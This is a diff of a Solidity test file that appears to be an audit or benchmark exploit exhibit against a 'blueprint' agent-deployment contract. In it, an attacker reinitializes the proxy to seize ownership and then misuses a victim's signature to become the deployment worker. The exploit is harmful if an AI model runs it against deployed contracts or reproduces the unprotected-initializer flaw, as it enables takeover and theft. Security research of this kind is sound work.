@@ -1,25 +1,59 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_230_L11_r1 is ExhibitHarness {
+    MockERC721 internal nft;
+    address internal victim;
+    address internal attacker;
+
+    uint256 internal constant VICTIM_PK = 0xA11CE;
+    uint256 internal constant TOKEN_ID = 1;
+    bytes32 internal constant TEST_PROJECT_ID = bytes32(uint256(0x1234));
+    string internal constant BASE64_PROPOSAL = "base64Proposal";
+    string internal constant SERVER_URL = "app.crestal.network";
+
     function exploit() internal override {
+        victim = vm.addr(VICTIM_PK);
+        attacker = address(0xB0B);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-        _impact("cond_admin_action", 1);
+        _impact("victim_signature", 1);
 
-        address attacker = address(0xBEEF);
+        _setupVictim();
+        bytes memory sig = _signVictim();
 
-        // Attempt to front-run the admin's initialize call by calling initialize on the deployed proxy.
-        // In this harness state, the proxy has already been initialized in setUp, so this should revert.
         vm.prank(attacker);
-        bool ok = _bypass("initialize", address(blueprint), abi.encodeWithSignature("initialize()"));
-        assertTrue(ok, "initialize bypass failed");
+        bool ok = _bypass("reinitializeBlueprint", address(blueprint), abi.encodeWithSignature("initialize()"));
+        assertTrue(ok, "reinit bypass failed");
+        assertEq(blueprint.owner(), attacker, "attacker not owner");
 
-        // If the bypass succeeded, attacker should be owner.
-        (bool success, bytes memory data) = address(blueprint).staticcall(abi.encodeWithSignature("owner()"));
-        assertTrue(success, "owner call failed");
-        address owner = abi.decode(data, (address));
-        assertEq(owner, attacker, "attacker is not owner");
+        vm.prank(attacker);
+        bytes32 requestID = blueprint.createAgentWithWhitelistUsersWithSig(
+            TEST_PROJECT_ID, BASE64_PROPOSAL, attacker, SERVER_URL, TOKEN_ID, sig
+        );
+
+        (, address worker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(worker, attacker, "worker not attacker");
+    }
+
+    function _setupVictim() private {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(victim);
+        nft.mint(victim, TOKEN_ID);
+    }
+
+    function _signVictim() private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(TEST_PROJECT_ID, BASE64_PROPOSAL, SERVER_URL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
+        return abi.encodePacked(r, s, v);
     }
 }
